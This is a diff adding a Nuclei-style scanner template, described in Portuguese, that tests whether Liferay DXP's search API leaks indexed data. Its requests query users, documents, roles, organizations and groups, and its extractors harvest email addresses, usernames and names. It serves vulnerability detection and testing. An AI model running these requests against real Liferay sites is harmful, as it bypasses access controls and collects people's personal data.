@@ -1,0 +1,101 @@
+id: liferay-search-api-bypass
+
+info:
+  name: Liferay DXP - Bypass de Restrições via Search API
+  author: pedroalmeida
+  severity: medium
+  description: |
+    Testa bypass de restrições de acesso usando a API de busca do Liferay.
+    Quando os endpoints diretos de usuários estão bloqueados (403), a Search API
+    pode expor dados indexados publicamente, incluindo informações de usuários.
+  reference:
+    - https://learn.liferay.com/w/dxp/using-search/search-pages-and-widgets/search-results
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:N
+    cvss-score: 4.3
+    cwe-id: CWE-639
+  metadata:
+    verified: true
+    max-request: 8
+  tags: liferay,bypass,search,api,enumeration
+
+http:
+  - method: GET
+    path:
+      # Buscar por usuários usando entryClassName
+      - "{{BaseURL}}/o/search/v1.0/search?search=entryClassName:com.liferay.portal.kernel.model.User"
+      - "{{BaseURL}}/o/search/v1.0/search?q=entryClassName:com.liferay.portal.kernel.model.User&pageSize=100"
+
+      # Buscar documentos
+      - "{{BaseURL}}/o/search/v1.0/search?search=entryClassName:com.liferay.document.library.kernel.model.DLFileEntry"
+
+      # Buscar organizações
+      - "{{BaseURL}}/o/search/v1.0/search?search=entryClassName:com.liferay.portal.kernel.model.Organization"
+
+      # Buscar roles
+      - "{{BaseURL}}/o/search/v1.0/search?search=entryClassName:com.liferay.portal.kernel.model.Role"
+
+      # Buscar grupos/sites
+      - "{{BaseURL}}/o/search/v1.0/search?search=entryClassName:com.liferay.portal.kernel.model.Group"
+
+      # Buscar tudo
+      - "{{BaseURL}}/o/search/v1.0/search?q=*&pageSize=50"
+
+      # POST method também pode funcionar
+      - "{{BaseURL}}/o/search/v1.0/search"
+
+    headers:
+      Content-Type: application/json
+      Accept: application/json
+
+    body: |
+      {
+        "search": "entryClassName:com.liferay.portal.kernel.model.User",
+        "pageSize": 100
+      }
+
+    matchers-condition: and
+
+    matchers:
+      - type: status
+        status:
+          - 200
+
+      - type: word
+        part: body
+        words:
+          - '"items"'
+          - '"entryClassName"'
+          - '"document"'
+        condition: or
+
+      - type: word
+        part: header
+        words:
+          - "application/json"
+
+    extractors:
+      - type: json
+        name: search-results
+        part: body
+        json:
+          - '.items[].document.emailAddress'
+          - '.items[].document.screenName'
+          - '.items[].document.firstName'
+          - '.items[].document.lastName'
+          - '.items[].document.userName'
+          - '.items[].title'
+
+      - type: json
+        name: entry-info
+        part: body
+        json:
+          - '.items[].entryClassName'
+          - '.items[].id'
+
+      - type: regex
+        name: email-leak
+        part: body
+        regex:
+          - '([a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,})'
+        group: 1
